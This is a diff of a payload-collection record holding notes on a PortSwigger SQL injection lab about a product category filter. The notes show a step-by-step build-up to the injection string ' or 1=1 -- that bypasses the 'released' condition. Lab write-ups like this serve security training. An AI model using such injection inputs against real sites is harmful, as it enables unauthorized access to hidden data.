@@ -1,5 +1,5 @@
 id: wsa/sql-injection/lab-01/notes.txt
-title: SQLi lab 01
+title: Notes
 category: Payloads
 tool: null
 vuln_class: Sql Injection
@@ -10,12 +10,9 @@ source_repo: Web-Security-Academy-Series
 source_path: sql-injection/lab-01/notes.txt
 source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/sql-injection/lab-01/notes.txt
 source_license: GPL-3.0-or-later
-upstream_hash: 4f1500369eeaaad39d684151e321b92b578a4cfae5c0a09c72fe2def19cb1878
-ingest_hash: 7c0db688013251d1eef74a24b01179b429f8a1485a98ac8fff3bd49394318c97
+upstream_hash: f2958ab72e432abc7dc0e353751f8da583d33aa36ca526d2ab941600c0933c04
+ingest_hash: f3ea131fd0f36b19f48a252f6dc87d6d9c2fc61674e2fd41e67004edbb650a6a
 canonical: false
 flagged_for_review: false
 pending_upstream_hash: ''
-body_md: |-
-  # SQLi lab 01
-
-  UNION-based data extraction.
+body_md: "https://portswigger.net/web-security/sql-injection/lab-retrieve-hidden-data\n\nSQL injection - product category filter\n\nSELECT * FROM products WHERE category = 'Gifts' AND released = 1 \n\nEnd goal: display all products both released and unreleased.\n\nAnalysis:\n\nSELECT * FROM products WHERE category = 'Pets' AND released = 1\n\nSELECT * FROM products WHERE category = ''' AND released = 1 \n\nSELECT * FROM products WHERE category = ''--' AND released = 1 \n\nSELECT * FROM products WHERE category = ''\n\nSELECT * FROM products WHERE category = '' or 1=1 --' AND released = 1 "
